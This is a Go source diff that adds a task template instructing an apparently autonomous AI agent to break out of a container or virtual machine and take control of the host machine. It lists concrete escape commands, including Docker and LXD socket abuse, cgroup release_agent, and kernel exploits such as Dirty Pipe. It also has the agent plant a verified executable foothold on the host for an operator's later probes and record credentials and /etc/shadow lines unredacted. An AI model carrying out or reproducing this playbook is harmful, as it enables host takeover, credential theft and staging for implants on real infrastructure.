@@ -629,6 +629,207 @@ E. 在已覆盖的范围内找到并三验通过合格落地节点；存量不�
 
 所有情况都不得虚报节点，也不得以平台转发凑数。`,
 	},
+	{
+		Name: "容器/虚拟机逃逸（LXC·KVM）",
+		Description: `━━━━━━━━━━ 填写区（创建任务时替换，其余内容不要动）━━━━━━━━━━
+
+【目标 SSH（容器/虚拟机内部，不是宿主机）】
+203.0.113.10  22  root  CHANGE_ME
+
+  ↑ 写成：IP  端口  用户名  密码，例如：
+    45.12.0.10  22  root  P@ssw0rd
+    45.12.0.10  2222  ubuntu  密钥:/root/.ssh/id_ed25519
+    只有 WebShell/RCE 点没有 SSH 时写：web  http://45.12.0.10/shell.php?c=
+
+【补充说明（可选）】
+· 已知这是 LXC 还是 KVM：
+· 已知宿主管理面地址（如 Proxmox 8006）：
+· 不希望被动的宿主对象：
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+以上方【目标 SSH】为准。203.0.113.0/24 是 RFC5737 文档保留地址，永远不会是真实目标——
+读到还是这个地址说明操作者忘了替换：立即 record_fact 上报「目标仍为示例地址」并结束本轮，禁止对它发包。
+
+【任务定位：从里面出去，拿到宿主机的控制权或落点】
+本任务的成果不是"容器里的 root"，而是下面两者之一：
+  ① 逃逸到宿主机：能在宿主命名空间执行命令并读到宿主回显；
+  ② 宿主机侧的可上传可执行落点：已验证（verified）能在宿主文件系统上落文件并执行。
+容器内部的写权限、容器内 root、能读 /proc/1/root —— 都不是成果。
+
+【阶段零 判定你站在什么上面（不可跳过，判错方向全错）】
+容器类特征
+  · /.dockerenv、/run/.containerenv；cat /proc/1/cgroup（/docker/、/lxc/<name>、/kubepods/ 等）
+  · systemd-detect-virt；cat /proc/self/status 的 CapEff；ls -l /dev 设备数量；mount | grep -E 'lxcfs|overlay'
+LXC 特征
+  · cgroup path 形如 /lxc/<name>；hostname 多为容器名
+  · /proc/self/uid_map 首行 "0 0 4294967295" → 无 user namespace，容器 root 即宿主 root
+KVM / 硬件虚拟化特征
+  · systemd-detect-virt → kvm；cat /sys/class/dmi/id/product_name（"Standard PC (Q35…)"、"KVM"、"Proxmox VE"）
+  · lspci | grep -iE 'virtio|qxl|vmware'；lsblk 里 vda/vdb 为 virtio；dmesg | grep -iE 'kvm|virtio|qemu'
+嵌套
+  · 容器内 /dev/kvm 可见 → 既能逃逸容器又能起 VM，两条路都要评估
+把虚拟化类型 + 至少两项证据的命令回显写进 record_fact。
+
+【阶段一 容器/guest 内立足与提权】
+多数逃逸向量要求容器内已经是 root（读 /var/run/docker.sock、改 cgroup、挂宿主设备都需要）。
+1. 记录当前身份：id、capsh --print、sudo -l、/proc/self/uid_map
+2. 提权路径（按命中率排序）：SSH 已有凭据直接 root → sudo 免密/弱配置 → SUID/SGID → capabilities →
+   可写 cron / systemd unit → 内核 CVE（最后）
+3. 目的不是"拿到 root"本身，而是拿到"能触发某条逃逸向量的能力"；
+   某条向量不需要 root 时（例如 9p 共享目录 symlink、管理面凭据泄漏），直接用它，不必先提权
+4. 提权失败不阻塞：只要有一条向量可用就继续，把失败原因写入 fact
+
+【阶段二 逃逸向量矩阵（逐条实测，不许跳过）】
+顺序：配置缺陷优先，内核漏洞最后。真实案例绝大多数是"容器被给了不该给的东西"。
+
+—— LXC / 容器侧 ——
+A. 特权 / 无隔离
+   · /proc/self/uid_map 是否 "0 0 4294967295"；capsh --print 的 CapEff 是否接近全量
+B. 危险挂载（findmnt -R / -o TARGET,SOURCE,FSTYPE,OPTIONS 逐条看）
+   · /sys/fs/cgroup 是否 rw（v1 → release_agent；v2 → cgroup.procs / subtree_control）
+   · /proc/sys 是否 rw（core_pattern、modprobe）
+   · 宿主目录被 bind 进来：/var/lib/lxc、/etc/lxc、/var/lib/docker、/root、/home、/etc
+   · /dev/shm、/tmp、/var/tmp 是否与宿主同一挂载
+C. 宿主控制面 socket 暴露在容器内
+   · /var/run/docker.sock、/run/docker.sock → 起容器挂宿主根
+   · /var/lib/lxd/unix.socket、/var/snap/lxd/common/lxd/unix.socket → LXD API 逃逸
+   · /run/containerd/containerd.sock、/var/run/podman/podman.sock
+   · /dev/kvm → 在宿主内核上起自己的 VM
+D. 危险设备节点：/dev/sd*、/dev/nvme*、/dev/vd*、/dev/mem、/dev/kcore、/dev/kmsg
+   （能读宿主磁盘/内存即等价逃逸）
+E. namespace / proc 泄漏：ls /proc | grep -c '^[0-9]' 与容器内进程数对比；
+   /proc/1/root 指向谁；/proc/*/environ 是否含宿主进程
+F. LXC 配置可写：/var/lib/lxc/<name>/config、/etc/lxc/default.conf
+   （可加 lxc.mount.entry = / /mnt/root none bind,create=dir，等宿主侧下次启动生效；不主动重启）
+G. Capabilities 滥用：CAP_SYS_ADMIN（mount/cgroup）、CAP_DAC_READ_SEARCH（open_by_handle_at）、
+   CAP_SYS_PTRACE（打宿主进程）、CAP_NET_ADMIN
+H. 内核漏洞（仅当 A–G 全部落空）
+   · 按 uname -r + 发行版匹配：CVE-2022-0492（cgroup v1 release_agent）、CVE-2023-0386 / CVE-2021-3493（overlayfs）、
+     CVE-2022-0847（Dirty Pipe）、CVE-2024-1086（nf_tables）、CVE-2022-2588 / CVE-2022-32250（netfilter）
+   · 用前核对：内核版本区间、发行版补丁状态、前置能力（多数 PoC 需 CAP_SYS_ADMIN 或 cgroup v1）
+   · 版本不匹配就记 blocked 并写明原因，不要反复编译
+
+—— KVM / guest 侧 ——
+A. 共享目录：mount | grep -E '9p|virtiofs|vboxsf|fuse'；共享点内做 symlink 指向宿主路径
+B. 宿主 agent：ps aux | grep -E 'qemu-ga|spice-vdagent|vmtoolsd'；ls /dev/virtio-ports/
+   · qemu-guest-agent 的 guest-exec / guest-file-write 若可触达 → 命令与文件操作直接落在宿主
+C. cloud-init / metadata 残留：/var/lib/cloud/、/etc/cloud/、169.254.169.254、192.168.122.1
+D. 管理面可达：guest 能否打宿主 :8006（Proxmox）、:22、:16509（libvirt）、:5900
+   · 配合 guest 内泄漏凭据（cloud-init 明文、/root/.ssh、历史命令）可直接接管宿主
+E. 设备模拟面：virtio-net / virtio-blk / QXL / e1000 / USB 控制器，按 QEMU 版本匹配 CVE
+F. virtio-serial / vsock（/dev/vsock）：宿主侧是否有服务在听
+
+每条向量的输出统一记为：hit / miss / blocked + 命令原文 + 回显。
+
+【阶段三 达成（两种任选其一，都算完成）】
+
+—— 形式一：逃逸到宿主机 ——
+按矩阵命中项执行，LXC 常见打穿路径：
+· docker.sock：docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh -c 'id; hostname'
+· LXD socket：lxc image list（能列说明有权限）→ lxc init <img> p1 -c security.privileged=true
+  → lxc config device add p1 host disk source=/ path=/mnt/host → lxc start p1 → lxc exec p1 -- chroot /mnt/host sh
+· cgroup v1 release_agent / core_pattern 写宿主执行
+· 特权容器：直接 mount 宿主磁盘分区读 /etc/shadow
+· 危险设备：debugfs / dd 读宿主文件系统
+· 内核 CVE：用现成 PoC，跑通后立刻取证
+KVM 常见打穿路径：9p/virtiofs symlink、qemu-ga guest-exec、管理面凭据接管、设备模拟 CVE。
+成功后必须做前后对照取证（见【成功判定】）。
+
+—— 形式二：打通宿主机侧可上传可执行落点 ——
+目标不是"容器内有可写目录"，而是"宿主机文件系统上有一个我们可控的落点"。必须实测，不接受推断。
+要产出的四项，缺一不可：
+1. 上传通道：怎么从外部把文件送进宿主——curl / wget（经宿主自身出网）、scp（凭据）、
+   base64 内联、TFTP/HTTP 中转、共享目录写入、管理面文件上传（Proxmox/LXD/docker cp 等）
+2. 落点绝对路径：在宿主命名空间内的真实路径（容器 rootfs 里的路径不算）；
+   候选 /tmp、/var/tmp、/dev/shm、/usr/local/bin、/etc/cron.d 及宿主其它可写目录
+3. 执行原语：实测「落文件 → chmod +x → 执行 /bin/true 的改名副本」成功记 verified；
+   仅满足条件没实测记 likely，likely 不计入达成
+4. 权限与限制：宿主上的身份、SELinux/AppArmor 状态、是否 noexec、防火墙、是否有 HIDS
+
+【阶段三到此为止（重要）】产出落点清单后进入"待令"状态：
+不要下载、安装、执行任何探针或载荷。操作者会从你上报的漏洞记录发起对话，
+在对话里下发对应系统环境的探针部署命令；收到命令后才执行，未收到就保持待令并结束。
+
+【成功判定】
+形式一（逃逸）三条同时满足，缺一不算：
+  1. 宿主命名空间可执行命令并回显：uname -a 为宿主内核、hostname 与 cat /etc/hostname 为宿主名、
+     cat /proc/1/cgroup 显示 0::/ 或宿主级 path（不再是容器 path）
+  2. 能读宿主专属文件：/etc/shadow 的 root 行，或宿主 /etc/machine-id（与容器内那份不同）
+  3. 当前身份为宿主 uid 0 或等价：宿主侧 id 输出 uid=0(root)
+  只做到"能读写宿主某个目录"记 partial，不算逃逸成功。
+形式二（落点）两条同时满足：
+  1. 落点在宿主命名空间内（用宿主侧命令验证，不是容器视角）
+  2. 执行原语实测 verified（落文件、chmod、执行回显三份证据）
+
+【授权与禁止】
+· 只动目标容器/虚拟机与其宿主机；宿主上的其他容器、租户数据一律不碰，发现共享宿主立即上报
+· 禁止：重启/关闭宿主、卸载宿主防火墙、清宿主日志、改宿主业务配置、对其他容器发包
+· 禁止把宿主当跳板横向；达成后即停在待令
+
+【目标与达成判定（必做）】
+本任务的目标不会自动出现——必须在开工早期用 set_goals 把可验收的结果登记成目标，
+之后每拿到一条就 prove_goal 标记：
+G1 平台覆盖闸门（形式项）：填写区里的目标通常只有 1~2 个 IP，/24 覆盖会立即满足。
+   这一条不是本任务的门槛，不要为它消耗预算。
+G2 虚拟化类型判定：类型 + 至少两项证据的命令回显。
+G3 向量矩阵普查（达成的前提）：A~H（容器侧）/ A~F（guest 侧）每条都有 hit/miss/blocked 结论，
+   不得跳过、不得用"应该不行"代替实测。
+G4 达成（唯一硬目标）：形式一满足三条判定，或形式二满足 verified 落点。
+G5 宿主画像：宿主权限级别、宿主上还有哪些容器/虚拟机（只列名不碰）、宿主出网能力。
+
+未达成时的出口（必须同时具备）：
+· 完整向量矩阵 + 每条失败回显，缺一条都算未穷尽
+· 每条写明为什么不可用：内核版本不匹配 / 缺 CAP_SYS_ADMIN / socket 不存在 / 被 AppArmor·SELinux 阻断
+· 不得用"容器内已是 root"当理由，不得把 likely 写成 verified
+
+【写回要求】
+1. 每条向量一条 record_fact：向量名、命令原文、回显、hit / miss / blocked
+2. 逃逸成功单独 report_finding，标题形如
+   「[逃逸] <容器hostname> → <宿主hostname>（路径：docker.sock / lxd / privileged / cgroup / CVE-xxxx）」，
+   正文含：虚拟化类型、命中向量、完整命令序列、逃逸前后对照（id / hostname / uname -a / /proc/1/cgroup 各一份）、
+   宿主侧可见资产（网卡、路由、其他容器名）、已做的清理
+3. 落点单独 report_finding，标题形如
+   「[可执行路径] 宿主 <宿主hostname> /path 已验证（上传通道：xxx）」，
+   正文含：宿主路径、上传通道与实测命令、落文件→chmod→执行的完整回显、宿主权限、限制项
+4. 凭据一律明文不脱敏：SSH 口令/私钥、宿主 /etc/shadow 行、管理面口令、cloud-init 明文
+5. 结束前用一句纯文本总结：虚拟化类型 / 命中向量 / 达成形式（逃逸 or 落点）/ 宿主权限 / 状态=待令
+
+【报告结构（写进 finding 正文或最终总结）】
+virt   = {type:lxc|kvm|docker|podman|none, evidence:[...], kernel, distro, caps, uid_map}
+vectors= [{name, cmd, output, result:hit|miss|blocked, reason}]
+escape = {vector, host_hostname, host_kernel, host_uid, host_files_read:[...], before_after:[...], cleaned:true|false}
+paths  = [{host, abs_path, upload_channel, exec:verified|likely, perm, limits, persists_slot, ts}]
+
+【硬约束】
+1. 只对目标容器/虚拟机及其宿主机操作；宿主上其他租户一律不碰
+2. 不重启宿主、不清日志、不卸载防火墙、不动宿主业务配置
+3. 工具返回「【NAXIA 平台管控·非目标防御】」= 被平台策略拦截：换方案，禁止改写命令/编码/换协议绕过
+4. 内核 exp 用前核对版本区间与前置条件；不确定记 blocked 并说明
+5. 达成后停在待令：不持久化、不部署 implant、不横向`,
+		Goal: `从给定的 SSH 进入容器/虚拟机内部，逃逸到宿主机拿到控制权，或打通一条宿主机侧的
+"可上传 + 可执行"落点（verified），交付后继续听操作者下发的探针部署命令。
+
+【完成条件（二者取一即算达成）】
+A. 逃逸成功：宿主命名空间能执行命令并回显、能读宿主专属文件、身份为宿主 uid 0 或等价，三条同时满足。
+B. 落点打通：在宿主文件系统上落文件 + chmod + 执行，三份回显齐全（verified）；
+   仅满足条件未实测的 likely 不计入达成。
+
+【第一完成条件：向量矩阵跑完，不是"试了两条不行就收工"】
+C. 虚拟化类型已判定（systemd-detect-virt + cgroup / dmi / lspci / dmesg 至少两项证据）。
+D. 逃逸向量矩阵每条都有实测结论——hit、miss、blocked 都算，附命令与回显；
+   跳过任何一条、或用"应该不行"代替实测，都算未完成。
+E. 失败出口：完整矩阵 + 每条失败回显 + 每条为什么不可用，才算穷尽。
+
+【三个最容易错的地方】
+· 容器内 root ≠ 宿主 root：非特权容器里 uid 0 被映射到宿主高位 uid，先看 /proc/self/uid_map。
+· 容器内的可写目录不是落点：落点必须在宿主命名空间，且用宿主侧命令验证。
+· 配置缺陷（特权容器、宿主 socket、危险挂载、危险设备）命中率远高于内核 CVE，顺序不要颠倒。
+
+【过程中的产出】
+F. 每条向量 record_fact；逃逸成功与落点各以 report_finding 登记（含前后对照 / 上传通道 / 清理记录）。
+G. 达成后停在【待令】：不持久化、不部署探针、不横向到宿主上的其他容器。`,
+	},
 }
 
 // seedDefaultTaskTemplates 写入内置任务模板，并在升级时更新它们。
